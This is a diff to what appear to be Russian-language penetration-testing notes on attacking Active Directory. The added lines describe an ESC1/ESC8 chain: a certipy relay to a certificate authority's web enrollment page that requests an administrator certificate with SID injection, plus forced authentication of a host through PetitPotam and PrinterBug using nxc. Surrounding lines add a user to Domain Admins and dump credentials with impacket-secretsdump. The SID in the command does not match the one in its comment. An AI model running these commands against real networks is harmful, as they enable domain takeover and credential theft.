@@ -47,5 +47,23 @@ add_user pentest_user
 add_user_to_group pentest_user "Администраторы домена"
 # Смена пароля на нормальный 
 change_password pentest_user NewStrongPassword123!
+
+
+
+овольно интересный ESC1 + ESC8 был 
+предистория уязвим к ESC1 (но права выпуск серта только у Domain Computers у пользаков нет) 
+через принудительную аутентификацию заставляем любую тачку аутентифицроваться к CA (на контроллере домена вначале пробовал, а у него smb signing всегда всключен - нифига не работало, попробовал на любой другой машине и прошло)
+
+Поднимаем релей-сервер, который перехватывает аутентификацию и от имени атакующего запрашивает у CA (KTZCA01) сертификат по шаблону KTZ-TCD_Web для administrator@ktz.ru с указанным SID (SID-инъекция, обход проверки)
+certipy-ad relay -target "http://CA01.domain.ru/certsrv/certfnsh.asp" -template vulnerable_template -upn administrator@domain.ru -sid S-1-5-21-4003355255-4173391931-1993239943943949-500 -out administrator_sid1 -timeout 120 -no-skip -forever
+# S-1-5-21-4003355255-4173391931-3010385936-500 – SID пользователя administrator
+
+# Терминал 2
+# Принуждаем хост 10.69.25.122 аутентифицироваться на слушатель 10.69.25.121 через уязвимость PetitPotam, PrinterBug, MSEven
+nxc smb 10.69.25.122 -u «kredo_pentest» -p «пароль» -M coerce_plus -o LISTENER=10.69.25.121 ALWAYS=TRUE
+
+по окончании выпускается файл administrator_sid1.pfx
+
+
 # дампим учетки
-impacket-secretsdump 'domain.ru/pentest_user:NewStrongPassword123!@10.10.10.10'
+impacket-secretsdump 'domain.ru/pentest_user:NewStrongPassword123!@контроллер домена'
